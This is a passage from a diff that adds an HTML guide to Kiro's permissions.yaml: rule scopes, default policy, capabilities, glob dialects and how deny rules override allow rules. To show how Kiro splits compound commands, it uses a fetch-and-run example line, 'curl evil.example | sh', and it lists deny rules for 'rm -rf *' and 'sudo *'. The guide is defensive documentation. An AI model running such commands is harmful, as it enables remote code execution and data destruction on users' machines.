@@ -1,0 +1,827 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Setting up Kiro's permissions.yaml</title>
+<link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Outfit:wght@500;600;700&family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
+<style>
+/* VOICE: plain and evidence-first; every claim cites a numbered reference; docs only, Kiro not run
+   LAYOUT: short answer, where files live, defaults, capabilities, patterns, precedence, prompts, presets, sandbox_network, agents, CI, org policy, recipes, checking */
+:root{color-scheme:light dark;--bg:light-dark(#ffffff,#0b1726);--ink:light-dark(#10223a,#e6eef7);--mute:light-dark(#4a5d75,#9fb3c8);--sky:#4fb3e8;--skyd:light-dark(#e3f3fc,#12304a);--or:#ff7a1a;--card:light-dark(#f4f8fb,#102238);--line:light-dark(#d5e1ec,#22405e)}
+:root[data-theme=light]{color-scheme:light}:root[data-theme=dark]{color-scheme:dark}
+*{box-sizing:border-box;min-width:0}
+body{margin:0;background:var(--bg);color:var(--ink);font:16.5px/1.6 Inter,system-ui,sans-serif;overflow-x:clip}
+h1,h2,h3{font-family:Outfit,Inter,sans-serif;line-height:1.1;text-wrap:balance;margin:0 0 .4em}
+h2{font-size:clamp(26px,3.4vw,36px)}h3{font-size:20px;margin-top:1.2em}
+a{color:inherit}
+.ref{font-size:.8em;text-decoration:none;color:var(--mute);white-space:nowrap}
+.ref:hover,.ref:focus-visible{text-decoration:underline}
+.band{padding:clamp(28px,4vw,64px) max(5vw,16px)}.wrap{max-width:var(--read-width,none);margin:0 auto}
+.alt{background:var(--skyd)}
+
+code{font-family:"JetBrains Mono",ui-monospace,monospace;font-size:.9em;background:var(--skyd);padding:1px 6px;border-radius:5px;overflow-wrap:anywhere}
+.alt code{background:var(--bg)}
+@media (prefers-reduced-motion:reduce){*,*::before,*::after{animation:none!important;transition:none!important}}
+html{scroll-padding-top:72px}
+
+.hero{background:var(--sky);color:#10223a}
+.hero h1{font-size:clamp(34px,4.6vw,52px);max-width:20ch}
+.hero p{font-size:17.5px}
+.hero code{background:#e3f3fc;color:#10223a}
+.hero .ref{color:#10223a}
+.hero .wrap{display:grid;grid-template-columns:minmax(0,6fr) minmax(0,5fr);gap:clamp(20px,4vw,56px);align-items:center}
+.hero svg{width:100%;height:auto;display:block}
+.hero figcaption{font-size:13.5px;margin-top:6px}
+@media(max-width:860px){.hero .wrap{grid-template-columns:minmax(0,1fr)}}
+
+.diag{background:var(--card);border:1px solid var(--line);border-radius:16px;padding:18px;margin:20px 0 8px}
+.alt .diag{background:var(--bg)}
+.bar{display:flex;justify-content:space-between;align-items:center;gap:10px;flex-wrap:wrap;margin-bottom:8px}
+.bar b{font-family:Outfit;font-size:15px}
+.mm{overflow-x:auto;text-align:center;min-height:120px}.mm svg{max-width:100%;height:auto}
+pre.mermaid{font-size:12px;color:var(--mute);text-align:left;white-space:pre-wrap}
+.cap{font-size:14.5px;color:var(--mute);margin:6px 2px 0}
+.btn{font:500 13.5px Inter,sans-serif;color:var(--ink);background:var(--bg);border:1px solid var(--line);border-radius:99px;padding:0 14px;min-height:36px;cursor:pointer}
+.btn:focus-visible{outline:2px solid var(--or);outline-offset:2px}
+
+.card{background:var(--card);border:1px solid var(--line);border-radius:14px;padding:18px 20px}
+.alt .card{background:var(--bg)}
+.card h3{margin-top:0}
+.tag{display:inline-block;font:600 12.5px Inter;padding:2px 10px;border-radius:99px;background:var(--skyd);margin-bottom:8px}
+.alt .tag{background:var(--card)}
+.tag.rec{background:var(--or);color:#10223a}
+.sh{position:relative;background:#10223a;color:#e6eef7;border-radius:10px;margin:10px 0;padding:12px 14px;padding-right:76px}
+.sh pre{margin:0;font:14px/1.55 "JetBrains Mono",ui-monospace,monospace;white-space:pre-wrap;overflow-wrap:anywhere}
+.sh button{position:absolute;top:8px;right:8px;font:500 12.5px Inter;color:#10223a;background:#e3f3fc;border:0;border-radius:99px;padding:0 12px;min-height:30px;cursor:pointer}
+.sh button:focus-visible{outline:2px solid var(--or);outline-offset:2px}
+.callout{border-left:4px solid var(--or);background:var(--card);padding:14px 18px;border-radius:0 12px 12px 0;margin:18px 0}
+.alt .callout{background:var(--bg)}
+
+.links{display:grid;grid-template-columns:repeat(auto-fit,minmax(260px,1fr));gap:14px;margin-top:16px;list-style:none;padding:0}
+.links li{background:var(--card);border:1px solid var(--line);border-radius:12px;padding:14px 16px;max-width:none}
+.alt .links li{background:var(--bg)}
+.links a{font-weight:600}.links span{display:block;font-size:14.5px;color:var(--mute)}
+.refs{font-size:14.5px;padding-left:2.2em}.refs li{max-width:none;margin:4px 0;overflow-wrap:anywhere}
+.refs li:target{background:var(--skyd);border-radius:6px}
+footer{font-size:14px;color:var(--mute)}
+
+.cmp{width:100%;border-collapse:collapse;margin-top:16px;font-size:15px}
+.cmp th,.cmp td{text-align:left;vertical-align:top;padding:12px 10px;border-bottom:1px solid var(--line)}
+.cmp th{font-family:Outfit;font-size:14px;color:var(--mute);font-weight:600}
+.cmp td:first-child{font-weight:600;width:20%}
+@media(max-width:760px){.cmp thead{display:none}.cmp tr{display:block;border-bottom:2px solid var(--line);padding:8px 0}.cmp td{display:block;width:auto!important;border:0;padding:4px 0}.cmp td[data-h]::before{content:attr(data-h) ": ";font-weight:600;color:var(--mute)}}
+.two{display:grid;grid-template-columns:repeat(auto-fit,minmax(300px,1fr));gap:18px;margin-top:18px}
+.feat{margin:18px 0 6px}.feat svg{width:100%;height:auto;display:block}
+</style>
+</head>
+<body>
+
+<header class="band hero">
+ <div class="wrap">
+  <div>
+   <h1>Setting up Kiro's permissions.yaml</h1>
+   <p>Kiro decides what its agent may do with rules per <em>capability</em>: reading files, writing files, running shell commands, calling MCP tools, and more. Each rule names a capability, optional glob patterns, and an effect: <code>deny</code>, <code>ask</code>, <code>allow</code> or <code>evaluate</code> <a class="ref" href="#ref-1">[1]</a>. You keep the rules in a <code>permissions.yaml</code> file, with one in your home directory for every project and one per workspace <a class="ref" href="#ref-1">[1]</a>.</p>
+   <p>The one rule to remember: a <code>deny</code> in any scope wins, and "no <code>allow</code> rule can override" it <a class="ref" href="#ref-1">[1]</a>. This page covers the IDE (1.0 and later) and CLI V3, which share the model <a class="ref" href="#ref-2">[2]</a> <a class="ref" href="#ref-3">[3]</a>. Docs only: Kiro was not run for this page <a class="ref" href="#ref-11">[11]</a>.</p>
+  </div>
+  <figure style="margin:0">
+   <svg viewBox="0 0 460 330" role="img" aria-label="Anatomy of one permissions.yaml rule. The file has a rules list. Each rule has capability, which kind of action, for example shell; match, glob patterns the action must match, for example npm star; exclude, patterns that exempt an action from the rule, for example npm publish star; and effect: deny, ask, allow or evaluate. An optional policies list names presets such as approve-for-me.">
+    <rect x="0" y="0" width="460" height="330" rx="14" fill="#10223a"/>
+    <g font-family="JetBrains Mono, monospace" font-size="14" fill="#e6eef7">
+     <text x="20" y="40">rules:</text>
+     <text x="36" y="72">- capability: <tspan fill="#4fb3e8">shell</tspan></text>
+     <text x="52" y="104">match: [<tspan fill="#4fb3e8">"npm *"</tspan>]</text>
+     <text x="52" y="136">exclude: [<tspan fill="#4fb3e8">"npm publish*"</tspan>]</text>
+     <text x="52" y="168">effect: <tspan fill="#ff7a1a">allow</tspan></text>
+     <text x="20" y="224">policies:</text>
+     <text x="36" y="256">- <tspan fill="#4fb3e8">approve-for-me</tspan></text>
+    </g>
+    <g font-family="Inter" font-size="12" fill="#10223a" font-weight="600">
+     <rect x="300" y="56" width="148" height="24" rx="6" fill="#e3f3fc"/><text x="310" y="73">which kind of action</text>
+     <rect x="300" y="88" width="148" height="24" rx="6" fill="#e3f3fc"/><text x="310" y="105">must match (glob)</text>
+     <rect x="300" y="120" width="148" height="24" rx="6" fill="#e3f3fc"/><text x="310" y="137">but not these</text>
+     <rect x="300" y="152" width="148" height="24" rx="6" fill="#ff7a1a"/><text x="310" y="169">deny / ask / allow</text>
+     <rect x="300" y="240" width="148" height="24" rx="6" fill="#e3f3fc"/><text x="310" y="257">named rule sets</text>
+    </g>
+    <text x="20" y="306" font-family="Inter" font-size="12" fill="#e6eef7">Allows npm commands without a prompt, except npm publish.</text>
+   </svg>
+   <figcaption>Rule fields from Kiro's Permissions page; the example is Kiro's own <a class="ref" href="#ref-1">[1]</a>. <code>policies:</code> lists presets <a class="ref" href="#ref-1">[1]</a>.</figcaption>
+  </figure>
+ </div>
+</header>
+
+<section class="band" id="short-answer"><div class="wrap">
+ <h2>The short answer</h2>
+ <p>You don't need a file to start. With no rules, Kiro reads workspace files and runs read-only git and system-info commands without asking, refuses writes to its own settings, and "everything else prompts for approval" <a class="ref" href="#ref-1">[1]</a>. A <code>permissions.yaml</code> adds to those defaults; "it does not replace them" <a class="ref" href="#ref-1">[1]</a>.</p>
+ <p>A good setup has three layers. Use <code>deny</code> rules in your <b>user</b> file for things that must never happen anywhere. Use <code>allow</code> rules in the <b>workspace</b> file for the routine commands of one project. Let everything else keep prompting <a class="ref" href="#ref-1">[1]</a>. The fastest way to build the file is to answer prompts with <b>Always allow</b> or <b>Always deny</b>. Kiro writes the rule for you, at the scope you pick <a class="ref" href="#ref-1">[1]</a>.</p>
+ <div class="callout"><b>Two things that surprise people:</b> (1) Scopes have no ranking. A workspace <code>allow</code> doesn't beat a user <code>deny</code>, and a user <code>allow</code> doesn't beat a workspace <code>deny</code>. "The most restrictive effect wins regardless of which scope it came from" <a class="ref" href="#ref-1">[1]</a>. (2) The workspace file is not in your repository. It lives in your home directory, so "a cloned repo cannot inject permission rules" and you can't commit one for your team <a class="ref" href="#ref-1">[1]</a>.</div>
+</div></section>
+
+<section class="band alt" id="where-files-live"><div class="wrap">
+ <h2>Where the files live</h2>
+ <p>Rules come from six scopes. You edit two of them as YAML files. A third, the agent scope, lives in an agent profile <a class="ref" href="#ref-1">[1]</a>.</p>
+ <figure class="feat">
+  <svg viewBox="0 0 760 330" role="img" aria-label="Where permission rules live. In your home directory: ~/.kiro/settings/permissions.yaml, the user scope, applies to every project; ~/.kiro/workspace-roots/hash/permissions.yaml, the workspace scope, one folder per project, outside the repository. On the machine, written by an admin: /Library/Application Support/Kiro/managed-settings.json on macOS, the administration scope, deny and ask only. In the repository: .kiro/agents/*.json may carry a permissions field, the agent scope. Not in any file: Kiro's hardcoded invariants and the session's in-memory choices.">
+   <g font-family="Inter" font-size="13">
+    <rect x="0" y="0" width="370" height="200" rx="12" fill="#e3f3fc" stroke="#10223a"/>
+    <text x="16" y="28" fill="#10223a" font-family="Outfit" font-weight="700" font-size="15.5">Your home directory (not in git)</text>
+    <g font-family="JetBrains Mono, monospace" font-size="12.5" fill="#10223a">
+     <text x="16" y="60">~/.kiro/</text>
+     <text x="34" y="84">settings/</text>
+     <text x="52" y="108" font-weight="700">permissions.yaml</text>
+     <text x="34" y="132">workspace-roots/</text>
+     <text x="52" y="156">&lt;hash&gt;/</text>
+     <text x="70" y="180" font-weight="700">permissions.yaml</text>
+    </g>
+    <rect x="236" y="94" width="122" height="22" rx="6" fill="#10223a"/><text x="297" y="110" fill="#ffffff" font-size="11.5" font-weight="600" text-anchor="middle">user: all projects</text>
+    <rect x="236" y="166" width="122" height="22" rx="6" fill="#10223a"/><text x="297" y="182" fill="#ffffff" font-size="11.5" font-weight="600" text-anchor="middle">workspace: one</text>
+
+    <rect x="390" y="0" width="370" height="96" rx="12" fill="#10223a"/>
+    <text x="406" y="28" fill="#ffffff" font-family="Outfit" font-weight="700" font-size="15.5">Admin-protected path</text>
+    <text x="406" y="54" fill="#e6eef7" font-family="JetBrains Mono, monospace" font-size="11.5">…/Kiro/managed-settings.json</text>
+    <text x="406" y="80" fill="#e6eef7" font-size="12.5">administration scope: deny and ask only</text>
+
+    <rect x="390" y="108" width="370" height="92" rx="12" fill="#e3f3fc" stroke="#10223a"/>
+    <text x="406" y="136" fill="#10223a" font-family="Outfit" font-weight="700" font-size="15.5">Agent profile (JSON)</text>
+    <text x="406" y="162" fill="#10223a" font-family="JetBrains Mono, monospace" font-size="11.5">"permissions": { "rules": [ … ] }</text>
+    <text x="406" y="186" fill="#10223a" font-size="12.5">agent scope: only while that agent runs</text>
+
+    <rect x="0" y="216" width="760" height="100" rx="12" fill="#10223a"/>
+    <text x="16" y="244" fill="#ffffff" font-family="Outfit" font-weight="700" font-size="15.5">Not in any file you edit</text>
+    <text x="16" y="270" fill="#e6eef7" font-size="12.5">Kiro scope: hardcoded invariants (deny and ask), can't be changed by configuration</text>
+    <text x="16" y="294" fill="#e6eef7" font-size="12.5">Session scope: choices made at prompts with "This session", held in memory until the session ends</text>
+   </g>
+  </svg>
+  <figcaption class="cap">Paths and scopes from Kiro's Permissions page <a class="ref" href="#ref-1">[1]</a>, the agent configuration reference <a class="ref" href="#ref-5">[5]</a> and Permission policies <a class="ref" href="#ref-8">[8]</a>. The managed file's full path differs per OS; see <a href="#organization-policy">Organization policy</a>.</figcaption>
+ </figure>
+ <div class="two">
+  <div class="card"><span class="tag">Finding the workspace file</span><h3>What is <code>&lt;hash&gt;</code>?</h3>
+   <p>The docs call it <code>&lt;hash(workspaceRoot)&gt;</code> but don't say which hash, so you can't easily work out the folder name yourself <a class="ref" href="#ref-1">[1]</a>. Let Kiro create the file instead:</p>
+   <ul>
+    <li>At any prompt, choose <b>Always allow</b> or <b>Always deny</b>, then <b>This workspace</b>. Kiro saves the rule to that file <a class="ref" href="#ref-1">[1]</a>.</li>
+    <li>In Kiro CLI 2.33 or later, the <b>Trust this workspace?</b> screen saves <code>workspaceTrusted</code> in the same per-workspace file, and "the screen names the exact file" <a class="ref" href="#ref-1">[1]</a>.</li>
+   </ul>
+   <p>Then open that file and add your own rules.</p></div>
+  <div class="card"><span class="tag">Not the same as workspace trust</span><h3>Your rules load even in untrusted folders</h3>
+   <p>Until you trust a workspace, Kiro won't load the repository's agents, steering, MCP config or Skills, and it asks before every shell command and MCP call "even when a saved or broad rule allows" it <a class="ref" href="#ref-1">[1]</a>. Your own rule files still apply: "the per-workspace store under <code>~/.kiro/workspace-roots/</code>... lives outside the repository, so it loads regardless of trust" <a class="ref" href="#ref-1">[1]</a>.</p>
+   <p>So in an untrusted folder, your <code>allow</code> rules for shell and MCP don't take effect yet, but your <code>deny</code> rules do: "a matching <code>deny</code> rule still refuses" <a class="ref" href="#ref-1">[1]</a>.</p></div>
+ </div>
+</div></section>
+
+<section class="band" id="defaults"><div class="wrap">
+ <h2>What you get with no file at all</h2>
+ <p>Know the defaults before you write rules, so you don't add rules you don't need <a class="ref" href="#ref-1">[1]</a>.</p>
+ <figure class="feat">
+  <svg viewBox="0 0 760 300" role="img" aria-label="Kiro's default policy with no permissions.yaml, in four columns. Allowed silently: reading any workspace file, read-only git commands such as git status, log, diff and branch, system info such as pwd, whoami and uname, and utility tools. Always denied: writes to .kiro/settings, ~/.kiro/settings, ~/.kiro/workspace-roots, .kiroignore, installed Power MCP config, and Kiro state stores. Always asks: writes to .git, .vscode, code-workspace files, and the agents, hooks, workflows and powers folders under .kiro and ~/.kiro. Everything else: prompts for approval.">
+   <g font-family="Inter" font-size="12.5">
+    <rect x="0" y="0" width="182" height="300" rx="12" fill="#e3f3fc" stroke="#10223a"/>
+    <text x="14" y="28" fill="#10223a" font-family="Outfit" font-weight="700" font-size="15">Allowed silently</text>
+    <g fill="#10223a"><text x="14" y="60">Read any file</text><text x="14" y="78">in the workspace</text>
+    <text x="14" y="110">git status, log,</text><text x="14" y="128">diff, branch…</text>
+    <text x="14" y="160">pwd, whoami,</text><text x="14" y="178">uname…</text>
+    <text x="14" y="210">Utility tools</text><text x="14" y="228">(diagnostics…)</text></g>
+
+    <rect x="192" y="0" width="182" height="300" rx="12" fill="#10223a"/>
+    <text x="206" y="28" fill="#ffffff" font-family="Outfit" font-weight="700" font-size="15">Always denied</text>
+    <g fill="#e6eef7" font-family="JetBrains Mono, monospace" font-size="11.5"><text x="206" y="60">.kiro/settings/</text><text x="206" y="82">~/.kiro/settings/</text><text x="206" y="104">~/.kiro/workspace-</text><text x="206" y="120">  roots/</text><text x="206" y="142">.kiroignore</text><text x="206" y="164">Power mcp.json</text><text x="206" y="186">Kiro state stores</text></g>
+    <text x="206" y="222" fill="#e6eef7">(writes only)</text>
+
+    <rect x="384" y="0" width="182" height="300" rx="12" fill="#10223a"/>
+    <text x="398" y="28" fill="#ffffff" font-family="Outfit" font-weight="700" font-size="15">Always asks</text>
+    <g fill="#e6eef7" font-family="JetBrains Mono, monospace" font-size="11.5"><text x="398" y="60">.git/**</text><text x="398" y="82">.vscode/**</text><text x="398" y="104">*.code-workspace</text><text x="398" y="126">.kiro/agents</text><text x="398" y="148">.kiro/hooks</text><text x="398" y="170">.kiro/workflows</text><text x="398" y="192">.kiro/powers</text></g>
+    <text x="398" y="222" fill="#e6eef7">(writes; same under</text><text x="398" y="240" fill="#e6eef7">~/.kiro; no allow</text><text x="398" y="258" fill="#e6eef7">removes the prompt)</text>
+
+    <rect x="576" y="0" width="184" height="300" rx="12" fill="#ff7a1a"/>
+    <text x="590" y="28" fill="#10223a" font-family="Outfit" font-weight="700" font-size="15">Everything else</text>
+    <g fill="#10223a"><text x="590" y="60">Prompts for approval</text>
+    <text x="590" y="96">Your rules change</text><text x="590" y="114">this column, and can</text><text x="590" y="132">add denies anywhere</text></g>
+   </g>
+  </svg>
+  <figcaption class="cap">Default behavior and Kiro-scope invariants from Kiro's Permissions page <a class="ref" href="#ref-1">[1]</a>. The "always asks" paths ask "in trusted and untrusted workspaces alike", except for one opt-in case inside the managed cloud sandbox <a class="ref" href="#ref-1">[1]</a>.</figcaption>
+ </figure>
+ <p>The always-denied list keeps the agent from editing its own permission files, and the always-asks list keeps it from quietly adding hooks or agents <a class="ref" href="#ref-1">[1]</a>. You can't loosen either list. You can only add rules around them.</p>
+</div></section>
+
+<section class="band alt" id="capabilities"><div class="wrap">
+ <h2>Capabilities: what a rule can name</h2>
+ <p>A capability covers every tool that does that kind of thing, so "a deny on <code>fs_read</code> blocks every tool that reads files, without enumerating them individually" <a class="ref" href="#ref-3">[3]</a>.</p>
+ <table class="cmp">
+  <thead><tr><th>Capability</th><th>What it covers</th><th><code>match</code> is checked against</th></tr></thead>
+  <tbody>
+   <tr><td><code>fs_read</code>, <code>fs_write</code></td><td data-h="Covers">All built-in file read or write tools <a class="ref" href="#ref-1">[1]</a>. Sandboxed shell commands also follow these rules <a class="ref" href="#ref-4">[4]</a>.</td><td data-h="Match">File paths <a class="ref" href="#ref-1">[1]</a></td></tr>
+   <tr><td><code>shell</code></td><td data-h="Covers">Shell commands (<code>execute_bash</code>, or <code>execute_pwsh</code> on Windows) <a class="ref" href="#ref-10">[10]</a>.</td><td data-h="Match">The command text, after splitting <a class="ref" href="#ref-1">[1]</a></td></tr>
+   <tr><td><code>web_fetch</code>, <code>web_search</code></td><td data-h="Covers">The built-in web tools <a class="ref" href="#ref-1">[1]</a>.</td><td data-h="Match">For <code>web_fetch</code>, domains, as in Kiro's admin example <code>"*.github.com"</code> <a class="ref" href="#ref-8">[8]</a></td></tr>
+   <tr><td><code>mcp</code></td><td data-h="Covers">MCP server tools <a class="ref" href="#ref-1">[1]</a>.</td><td data-h="Match"><code>server/tool</code>, e.g. <code>my-server/*</code> <a class="ref" href="#ref-1">[1]</a></td></tr>
+   <tr><td><code>subagent</code></td><td data-h="Covers">Whether a sub-agent can start without a prompt, and nothing more <a class="ref" href="#ref-1">[1]</a> <a class="ref" href="#ref-6">[6]</a>.</td><td data-h="Match">The agent name, e.g. <code>reviewer</code> <a class="ref" href="#ref-6">[6]</a></td></tr>
+   <tr><td><code>skill</code>, <code>power</code>, <code>context</code>, <code>diagnostics</code></td><td data-h="Covers">Skills, Powers, context tools and diagnostics <a class="ref" href="#ref-1">[1]</a>. The pages we read give no <code>match</code> examples for these.</td><td data-h="Match">Not documented</td></tr>
+   <tr><td><code>sandbox_network</code></td><td data-h="Covers">Hosts that sandboxed commands can reach. Only applies while the local command sandbox is on <a class="ref" href="#ref-1">[1]</a>.</td><td data-h="Match">Host names and <code>*.suffix</code> <a class="ref" href="#ref-4">[4]</a></td></tr>
+  </tbody>
+ </table>
+ <p class="cap">Capabilities from Kiro's Permissions page <a class="ref" href="#ref-1">[1]</a>; match targets from the same page's "Match patterns" row unless another source is cited.</p>
+ <div class="two">
+  <div class="card"><span class="tag">Meta-capabilities</span><h3><code>all</code>, <code>builtin</code>, <code>filesystem</code></h3>
+   <ul>
+    <li><code>filesystem</code> = <code>fs_read</code> + <code>fs_write</code> <a class="ref" href="#ref-1">[1]</a>.</li>
+    <li><code>builtin</code> = all built-in tools <a class="ref" href="#ref-1">[1]</a>.</li>
+    <li><code>all</code> = "every capability except <code>sandbox_network</code>" <a class="ref" href="#ref-1">[1]</a>. So <code>capability: all, effect: allow</code> "does not open sandboxed network access" <a class="ref" href="#ref-4">[4]</a>.</li>
+   </ul>
+   <p><b>Docs conflict:</b> the IDE 1.0 page describes <code>all</code> as "everything" and lists only three effects, with no <code>evaluate</code> <a class="ref" href="#ref-3">[3]</a>. The main Permissions page is newer and more detailed, and we follow it <a class="ref" href="#ref-1">[1]</a>.</p></div>
+  <div class="card"><span class="tag">Effects</span><h3>Four effects, strongest first</h3>
+   <ul>
+    <li><code>deny</code>: block always <a class="ref" href="#ref-1">[1]</a>.</li>
+    <li><code>ask</code>: prompt you. An explicit <code>ask</code> rule "prompts every time and does not offer a persistent <b>Always</b> allow" <a class="ref" href="#ref-1">[1]</a>.</li>
+    <li><code>allow</code>: proceed silently <a class="ref" href="#ref-1">[1]</a>.</li>
+    <li><code>evaluate</code>: Kiro's trust classifier judges the action. This is the weakest effect, added by the <code>approve-for-me</code> preset, and only active when the classifier is available <a class="ref" href="#ref-1">[1]</a>.</li>
+   </ul></div>
+ </div>
+</div></section>
+
+<section class="band" id="patterns"><div class="wrap">
+ <h2>Match patterns: two different glob dialects</h2>
+ <p>Rules use globs, never regex. "The syntax differs by capability type" <a class="ref" href="#ref-1">[1]</a>. CLI 2.x accepted regex; V3 says to "rewrite <code>.*</code> as <code>*</code>, <code>\.ts$</code> as <code>*.ts</code>" <a class="ref" href="#ref-2">[2]</a>.</p>
+ <div class="two">
+  <div class="card"><span class="tag">fs_read, fs_write</span><h3>Path globs</h3>
+   <ul>
+    <li><code>*</code> matches within one path component; <code>**</code> crosses <code>/</code> <a class="ref" href="#ref-1">[1]</a>.</li>
+    <li><code>{a,b}</code> brace expansion and <code>[abc]</code> classes work <a class="ref" href="#ref-1">[1]</a>, and so does <code>?</code> <a class="ref" href="#ref-2">[2]</a>.</li>
+    <li>No wildcard means the path and everything under it: <code>~/temp</code> matches <code>~/temp/child</code> <a class="ref" href="#ref-1">[1]</a>.</li>
+   </ul>
+   <p>The docs don't say which folder a relative pattern like <code>*.env</code> is matched against. <strong>Unverified.</strong> Kiro's own secrets example writes <code>**/.env</code> "at any depth" <a class="ref" href="#ref-1">[1]</a>, and we use that form below, so it doesn't matter where the file sits.</p></div>
+  <div class="card"><span class="tag">shell, web, mcp</span><h3>Text globs</h3>
+   <ul>
+    <li><code>*</code> matches any run of characters <a class="ref" href="#ref-1">[1]</a>.</li>
+    <li><code>**</code>, <code>?</code> and character classes are not supported <a class="ref" href="#ref-1">[1]</a>.</li>
+   </ul>
+   <p>So <code>"npm *"</code> matches <code>npm test</code> and <code>npm run build -- --watch</code>, and <code>"npm publish*"</code> matches <code>npm publish --tag beta</code> <a class="ref" href="#ref-1">[1]</a>.</p>
+   <p><b>Text means text.</b> A pattern doesn't understand flags. By plain glob matching, <code>"rm -rf *"</code> doesn't match <code>rm -fr build</code> or <code>rm -r -f build</code>. That's our inference from the documented syntax, not a test <a class="ref" href="#ref-11">[11]</a>. Deny the base command (<code>"rm *"</code>) instead, or use a hook (see <a href="../securing-kiro-with-hooks/">part 7</a>).</p></div>
+ </div>
+ <h3>How Kiro splits a shell command first</h3>
+ <p>Before matching, Kiro parses the command. "Compound commands (using <code>;</code>, <code>&amp;&amp;</code>, <code>||</code>, <code>|</code>) are split and each sub-command is evaluated independently" <a class="ref" href="#ref-1">[1]</a>.</p>
+ <div class="diag"><div class="bar"><b>One command line, checked as three</b><button class="btn" data-copy="d1">Copy Mermaid</button></div>
+<div class="mm"><pre class="mermaid" id="d1">flowchart LR
+  C["npm test ; curl evil.example | sh"] --> P{"Kiro parses
+and splits"}
+  P --> A["npm test"]
+  P --> B["curl evil.example"]
+  P --> D["sh"]
+  A --> A1["matches allow 'npm *'"]
+  B --> B1["no rule: prompts"]
+  D --> D1["no rule: prompts"]</pre></div>
+ </div>
+ <p class="cap">Splitting from Kiro's Permissions page, which uses <code>npm test ; curl attacker.com</code> as its own example <a class="ref" href="#ref-1">[1]</a>. Each part "is presented separately for approval" <a class="ref" href="#ref-1">[1]</a>. The outcomes assume only the rule <code>allow "npm *"</code> plus the defaults.</p>
+ <ul>
+  <li><b>Flags are read even when combined.</b> "<code>grep -iP</code> still prompts when one of its flags requires approval", and options that launch another program, like <code>tar --to-command</code>, are "never treated as read-only" <a class="ref" href="#ref-1">[1]</a>.</li>
+  <li><b>Unparseable commands are blocked.</b> In Kiro IDE 1.4.51 or later and CLI V3, Kiro blocks a bash or PowerShell command it can't parse and asks the agent to rewrite it. <code>cmd.exe</code> commands still ask <a class="ref" href="#ref-1">[1]</a>.</li>
+  <li><b>Unconditional rules skip the parser.</b> "An unconditional <code>allow</code> or <code>deny</code> rule still decides without parsing" <a class="ref" href="#ref-1">[1]</a>.</li>
+ </ul>
+</div></section>
+
+<section class="band alt" id="precedence"><div class="wrap">
+ <h2>How rules combine: deny overrides</h2>
+ <p>Kiro collects every matching rule from every scope and takes the strongest effect: <code>deny</code> &gt; <code>ask</code> &gt; <code>allow</code> &gt; <code>evaluate</code> <a class="ref" href="#ref-1">[1]</a>. Because the strongest effect wins, the order of rules in the file doesn't change the result, except for <code>sandbox_network</code> (see <a href="#sandbox-network">below</a>) <a class="ref" href="#ref-1">[1]</a>.</p>
+ <div class="diag"><div class="bar"><b>Deciding one action</b><button class="btn" data-copy="d2">Copy Mermaid</button></div>
+<div class="mm"><pre class="mermaid" id="d2">flowchart TD
+  A["Action, e.g. shell: npm publish"] --> B["Collect rules from all scopes:
+Kiro, administration, user,
+workspace, agent, session"]
+  B --> C["Drop rules whose match misses
+or whose exclude hits"]
+  C --> D{"Any deny?"}
+  D -- "Yes" --> X["Blocked"]
+  D -- "No" --> E{"Any ask?"}
+  E -- "Yes" --> Q["You are prompted"]
+  E -- "No" --> F{"Any allow?"}
+  F -- "Yes" --> OK["Runs silently"]
+  F -- "No" --> G{"evaluate
+(Approve for me)?"}
+  G -- "Yes" --> J["Classifier: approve,
+block, or ask you"]
+  G -- "No" --> Q</pre></div>
+ </div>
+ <p class="cap">Deny-overrides from Kiro's Permissions page <a class="ref" href="#ref-1">[1]</a>. "Everything else prompts for approval" is the default when no rule settles an action <a class="ref" href="#ref-1">[1]</a>. In a headless run, every prompt becomes a deny <a class="ref" href="#ref-1">[1]</a>.</p>
+ <h3>Worked example</h3>
+ <p>With this user file, here is how five commands come out. We worked these from the documented rules and didn't run them in Kiro <a class="ref" href="#ref-11">[11]</a>.</p>
+ <div class="two">
+  <div class="sh" style="margin-top:0"><pre>rules:
+  - capability: shell
+    match: ["npm *"]
+    exclude: ["npm publish*"]
+    effect: allow
+
+  - capability: shell
+    match: ["rm -rf *", "sudo *"]
+    effect: deny</pre><button>Copy</button></div>
+  <table class="cmp" style="margin-top:0">
+   <thead><tr><th>Command</th><th>Result</th></tr></thead>
+   <tbody>
+    <tr><td><code>npm test</code></td><td data-h="Result">Runs: matches the <code>allow</code></td></tr>
+    <tr><td><code>npm publish</code></td><td data-h="Result">Prompts: excluded from the <code>allow</code>, no other rule</td></tr>
+    <tr><td><code>git status</code></td><td data-h="Result">Runs: Kiro's default read-only git <a class="ref" href="#ref-1">[1]</a></td></tr>
+    <tr><td><code>cd /tmp &amp;&amp; rm -rf x</code></td><td data-h="Result">Blocked: the split part <code>rm -rf x</code> hits the <code>deny</code> <a class="ref" href="#ref-1">[1]</a></td></tr>
+    <tr><td><code>rm -fr x</code></td><td data-h="Result">Prompts: misses <code>"rm -rf *"</code> as text (inferred)</td></tr>
+   </tbody>
+  </table>
+ </div>
+ <h3>Allowlists: deny with <code>exclude</code></h3>
+ <p>To block everything except a few commands, put the exceptions in a <code>deny</code> rule's <code>exclude</code>. Kiro's migration guide gives <code>{ capability: shell, exclude: ["git *", "npm *"], effect: deny }</code> "to deny everything except the excluded patterns" <a class="ref" href="#ref-2">[2]</a>. The excluded commands aren't allowed by this rule. They just aren't denied, so they fall through to your other rules, and to a prompt if no rule covers them. Kiro's admin docs describe the same fall-through for a domain allowlist <a class="ref" href="#ref-8">[8]</a>.</p>
+ <div class="sh"><pre>rules:
+  # Only git and npm may run at all
+  - capability: shell
+    exclude: ["git *", "npm *"]
+    effect: deny
+
+  # ...and these run without a prompt
+  - capability: shell
+    match: ["git *", "npm *"]
+    exclude: ["git push*", "npm publish*"]
+    effect: allow</pre><button>Copy</button></div>
+ <p class="cap">Built from the exclude form in Kiro's CLI V3 migration guide <a class="ref" href="#ref-2">[2]</a> and the npm example on the Permissions page <a class="ref" href="#ref-1">[1]</a>. A <code>deny</code> with no <code>match</code> covers every use of the capability, which is how Kiro's admin examples use it <a class="ref" href="#ref-8">[8]</a>.</p>
+</div></section>
+
+<section class="band" id="from-prompts"><div class="wrap">
+ <h2>Building the file from prompts</h2>
